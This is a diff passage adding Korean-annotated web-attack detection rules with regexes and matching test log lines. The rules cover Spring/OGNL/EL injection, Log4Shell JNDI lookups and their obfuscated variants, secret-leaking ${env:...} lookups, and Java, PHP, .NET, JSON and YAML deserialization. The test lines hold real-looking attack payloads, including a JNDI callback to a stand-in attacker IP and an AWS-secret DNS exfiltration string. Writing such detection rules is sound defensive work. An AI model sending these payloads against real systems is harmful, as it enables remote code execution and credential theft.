+    sel: {c-uri|re: '(?i)(java\.lang\.(runtime|processbuilder)|getruntime\s*\(\s*\)\s*\.\s*exec|new\s+processbuilder\s*\(|javax\.script\.scriptenginemanager)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=$%7BT(java.lang.Runtime).getRuntime().exec(''id'')%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.action?x=new+ProcessBuilder(''id'').start() HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/java/runtime-tutorial.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-spel-type-expression
+  title: 스프링 표현식 T(...) 를 이용한 코드 실행 시도
+  description: T(java.lang.Runtime) 같은 스프링 표현식(SpEL)을 파라미터·헤더에 넣어 서버에서 자바 코드를 실행하려는 시도.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)[#$]\{\s*T\s*\(\s*(java|javax|org)\.[\w.]+\s*\)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?q=%23%7BT(java.lang.System).getenv()%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?q=T(1) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=spring+expression HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ognl-member-access
+  title: OGNL 표현식(#_memberAccess 등) 주입
+  description: '%{...} 안에 #_memberAccess, @ognl.OgnlContext@ 를 넣어 Struts 류 자바 프레임워크의 보안 제한을 풀고 명령을 실행하려는 시도.'
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)(#_memberaccess|@ognl\.ognlcontext@|ognlcontext|#context\s*\[\s*[''\"]?(xwork|com\.opensymphony)|@java\.lang\.runtime@)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.action?x=%25%7B(%23_memberAccess%5B''allowStaticMethodAccess''%5D=true)%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.action?x=%25%7B@java.lang.Runtime@getRuntime().exec(''id'')%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.action?name=member+access HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ognl-variable-assignment
+  title: '%{(#변수=...)} 형태의 OGNL 표현식 주입'
+  description: '%{(#a=...)} 처럼 OGNL 변수 대입 문법을 파라미터에 넣어 서버 쪽 표현식 평가를 노리는 시도.'
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '[%$]\{\s*\(?\s*#\w+\s*=|\(#\w+=@'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.action?x=%25%7B(%23a=1)%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=$%7B(%23cmd=''id'')%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?discount=%25%7Bten%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /page%231 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-spring-classloader-binding
+  title: class.module.classLoader 파라미터 바인딩 악용
+  description: 파라미터 이름에 class.module.classLoader 나 class.classLoader 를 넣어 자바 객체 바인딩으로 서버 설정을 바꾸고 웹셸을 쓰려는 시도.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)(^|[?&])class(\.module)?\.classloader\.|[?&]class\[[''\"]?(module|classloader)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app?class.module.classLoader.resources.context.parent.pipeline.first.pattern=x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app?class.classLoader.URLs[0]=x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /school?class=3&grade=2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app?css.class=loader HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-el-implicit-object
+  title: JSP EL 내장 객체(pageContext 등) 주입
+  description: ${pageContext...}, ${applicationScope} 같은 자바 EL 표현식을 입력값에 넣어 서버 내부 정보에 접근하려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)[$#]\{\s*(pagecontext|applicationscope|sessionscope|requestscope|initparam|facescontext|header\s*\[)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=$%7BpageContext.request.serverName%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=%23%7BfacesContext.externalContext%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=pagecontext+guide HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-jndi-lookup-in-url
+  title: 주소 파라미터의 ${jndi:...} 원격 조회 주입
+  description: ${jndi:ldap://...} 를 파라미터에 넣어, 이를 로그로 남기는 자바 프로그램이 공격자 서버에서 코드를 받아 실행하게 하려는 공격.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)\$\{\s*jndi\s*:\s*(ldaps?|rmi|dns|iiop|corba|nds|nis|https?)\s*:'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?q=$%7Bjndi:ldap://198.51.100.9:1389/a%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?user=%24%7Bjndi%3Armi%3A%2F%2F198.51.100.9%2Fx%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=jndi+ldap+configuration HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-jndi-lookup-in-useragent
+  title: User-Agent 헤더의 ${jndi:...} 원격 조회 주입
+  description: 헤더는 거의 항상 로그에 남기 때문에 User-Agent 에 ${jndi:...} 를 넣어 서버 뒤의 자바 프로그램을 노리는 대량 공격이 흔하다.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-useragent|re: '(?i)\$\{[^}]{0,30}jndi\s*:|\$\{\s*\$\{[^}]{0,20}\}\s*[jndi]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "${jndi:ldap://198.51.100.9/a}"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 404 512 "-" "Mozilla/5.0 ${${lower:j}ndi:dns://x.example.com}"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_6) Safari/605.1.15 NAVER(inapp; search; 2000; 12.10.1)"'}
+- key: wa-jndi-lookup-case-obfuscation
+  title: ${lower:j}·${upper:n} 으로 감춘 JNDI 주입
+  description: ${${lower:j}ndi:...} 처럼 lower/upper 조회로 글자를 쪼개 jndi 문자열 탐지를 피하는 변형.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)\$\{\s*(lower|upper)\s*:\s*[a-z:$/]\s*\}'}
+    sel_ua: {c-useragent|re: '(?i)\$\{\s*(lower|upper)\s*:\s*[a-z:$/]\s*\}'}
+    condition: sel or sel_ua
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?x=$%7B$%7Blower:j%7Dndi:ldap://198.51.100.9/a%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?x=lower+upper+case HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-jndi-lookup-default-obfuscation
+  title: ${::-j} 기본값 문법으로 감춘 JNDI 주입
+  description: ${::-j}${::-n}${::-d}${::-i} 처럼 '값이 없으면 기본값' 문법으로 jndi 글자를 한 자씩 만들어 탐지를 피하는 변형.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '\$\{[^}$]{0,20}:-[jndilap:/]\}'}
+    sel_ua: {c-useragent|re: '\$\{[^}$]{0,20}:-[jndilap:/]\}'}
+    condition: sel or sel_ua
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?x=$%7B$%7B::-j%7D$%7B::-n%7Ddi:ldap://198.51.100.9/a%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "${${env:NaN:-j}ndi:ldap://198.51.100.9/a}"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?x=$%7BHOME:-/root%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-log4j-env-leak-lookup
+  title: ${env:...}·${sys:...} 조회로 서버 비밀값을 빼내려는 시도
+  description: ${env:AWS_SECRET_ACCESS_KEY} 같은 조회 문법을 넣어 로그 처리 중 환경변수·시스템 속성 값을 외부 DNS 질의 등으로 흘리게 하려는 시도.
+  level: high
+  tags: [attack.credential_access, attack.t1552, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)\$\{\s*(env|sys|java|main|bundle|ctx|spring|k8s|docker|log4j|base64|sd|web):[\w.-]+(:-[^}]*)?\}'}
+    sel_ua: {c-useragent|re: '(?i)\$\{\s*(env|sys|java|main|bundle|ctx|spring|k8s|docker|log4j|base64|sd|web):[\w.-]+(:-[^}]*)?\}'}
+    condition: sel or sel_ua
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?q=$%7Benv:AWS_SECRET_ACCESS_KEY%7D.x.example.com HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0 ${sys:java.version}"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?q=env+settings HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-deser-java-base64
+  title: 자바 직렬화 객체(base64 rO0AB)를 담은 요청
+  description: rO0AB 로 시작하는 문자열은 base64 로 인코딩한 자바 직렬화 객체다. 파라미터·쿠키로 넘겨 역직렬화 취약점으로 원격 명령을 실행하려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri-raw|contains|cased: rO0AB}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app?state=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app?state=ro0abc123 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-deser-java-hex
+  title: 자바 직렬화 매직값(aced0005)을 담은 요청
+  description: aced0005 는 자바 직렬화 데이터의 첫 바이트를 16진수로 쓴 것이다. 파라미터에 이를 넣어 역직렬화 취약점을 노리는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri-raw|re: '(?i)(^|[=&/?])(%ac%ed%00%05|aced0005[0-9a-f]{4})'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app?data=aced00057372001a HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /invoker?d=%AC%ED%00%05sr HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app?id=acedemy2026 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /color?hex=aced00 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-deser-php-object
+  title: PHP 직렬화 객체(O:숫자:"클래스")를 담은 요청
+  description: O:8:"stdClass":1:{...} 형태의 PHP 직렬화 객체를 파라미터에 넣어, unserialize 를 쓰는 프로그램에서 위험한 클래스를 실행시키려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '\b[OC]:\d{1,3}:\"[\w\\]{1,100}\":\d{1,3}:\{'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /page?data=O:8:%22stdClass%22:1:%7Bs:4:%22file%22;s:4:%22/tmp%22;%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /page?data=O:8&x=1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=a:2:%7B HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-deser-dotnet-binaryformatter
+  title: .NET BinaryFormatter 직렬화 데이터(AAEAAAD/////)를 담은 요청
+  description: AAEAAAD///// 로 시작하는 base64 는 .NET BinaryFormatter 직렬화 데이터다. ViewState·파라미터로 넘겨 원격 코드 실행을 노리는 공격에 쓰인다.
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel:
+      c-uri-raw|contains|cased: [AAEAAAD/////, AAEAAAD%2F%2F%2F%2F%2F]
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.aspx?d=AAEAAAD/////AQAAAAAAAAAMAgAAAF HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.aspx?d=AAEAAAB12345 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-deser-json-type-gadget
+  title: JSON 의 $type/@type 에 위험 클래스를 지정한 역직렬화 시도
+  description: '"$type":"System...." 나 "@type":"com...." 처럼 JSON 안에 클래스 이름을 넣어 Json.NET·Fastjson 류 역직렬화로 코드를 실행하려는 시도.'
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)[\"''](\$type|@type)[\"'']\s*:\s*[\"''](system\.(windows|diagnostics|management|configuration|data|io)|com\.sun\.|org\.apache\.|java\.net\.|javax\.|com\.alibaba\.)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?json=%7B%22$type%22:%22System.Windows.Data.ObjectDataProvider,PresentationFramework%22%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?d=%7B%22@type%22:%22com.sun.rowset.JdbcRowSetImpl%22%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?json=%7B%22type%22:%22notice%22%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-deser-yaml-tag
+  title: YAML 위험 태그(!!python/object 등)를 담은 요청
+  description: '!!python/object/apply, !!javax.script.ScriptEngineManager 같은 YAML 태그를 넣어 YAML 을 읽는 프로그램이 임의 객체를 만들고 코드를 실행하게 하려는 시도.'
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)!!(python/(object|name|module)|javax\.script\.|java\.net\.url|java\.lang\.|com\.sun\.|ruby/(object|hash))'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?cfg=!!python/object/apply:os.system+%5B%22id%22%5D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=python+yaml+safe_load HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?msg=wow!! HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-prototype-pollution
+  title: __proto__ / constructor.prototype 를 이용한 프로토타입 오염
+  description: __proto__[isAdmin]=true 처럼 자바스크립트 객체의 원형을 바꾸는 파라미터를 넣어 권한 상승·코드 실행을 노리는 시도.
+  level: high
+  tags: [attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)__proto__\s*(\[|\.|=|\]|\"\s*:)|constructor[''\"]?\]?\s*(\.|\[)\s*[''\"]?prototype\s*(\.|\[|\]|=)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?__proto__[isAdmin]=true HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?a[constructor][prototype][polluted]=1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/js/prototype-chain.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?constructor=builder HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
